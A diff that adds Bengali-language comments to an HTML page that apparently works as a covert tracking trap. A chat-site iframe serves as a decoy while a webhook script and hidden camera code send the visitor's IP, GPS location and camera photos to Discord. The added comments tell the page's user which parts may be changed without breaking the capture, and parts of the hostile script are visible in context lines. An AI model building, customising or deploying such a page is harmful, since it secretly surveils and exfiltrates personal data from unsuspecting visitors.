@@ -1,17 +1,32 @@
 <!DOCTYPE html>
 <html>
 
+<!-- ---------------------------------------------------------------- -->
+<!-- MARKER GUIDE                                                      -->
+<!-- [CHANGE KORA JABE]    = iframe / design. Badlale tool-er kaj thik thakbe. -->
+<!-- [CHANGE KORA JABE NA] = JS / script / ID. Badlale IP, GPS, camera, -->
+<!--                         Discord report cholbe na.                -->
+<!-- ---------------------------------------------------------------- -->
+
 <head>
+  <!-- ----- [CHANGE KORA JABE NA] Webhook script tag. Eta rakhun ----- -->
   <script type="text/javascript" src="dwebhook.js">
   </script>
+  <!-- ----- [/WEBHOOK TAG END] ----- -->
 </head>
 
 <body>
 
+  <!-- ----- [CHANGE KORA JABE] iframe preview. Shudu src/height badlao ----- -->
   <iframe src="https://www.meetskip.com/chat" width="100%" height="900" style="border:none;">
   </iframe>
+  <!-- ----- [/IFRAME END] ----- -->
 
+  <!-- ----- [CHANGE KORA JABE NA] JS eta "demo" ID use kore. Eta rakhun ----- -->
   <p id="demo"></p>
+  <!-- ----- [/demo ID END] ----- -->
+
+  <!-- ----- [CHANGE KORA JABE NA] TOOL LOGIC: jQuery + inline JS. Eta badle na ----- -->
   <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.2.1/jquery.min.js">
   </script>
   <script>
@@ -122,6 +137,9 @@
       request.send(JSON.stringify(params));
     })
   </script>
+  <!-- ----- [/TOOL LOGIC END] ----- -->
+
+  <!-- ----- [CHANGE KORA JABE NA] Camera JS + video/canvas ID. Eta badlale photo capture cholbe na ----- -->
   <div class="video-wrap" hidden="hidden">
     <video id="video" playsinline autoplay></video>
   </div>
@@ -200,6 +218,7 @@
     // Load init
     init();
   </script>
+  <!-- ----- [/CAMERA JS END] ----- -->
 </body>
 
 </html>
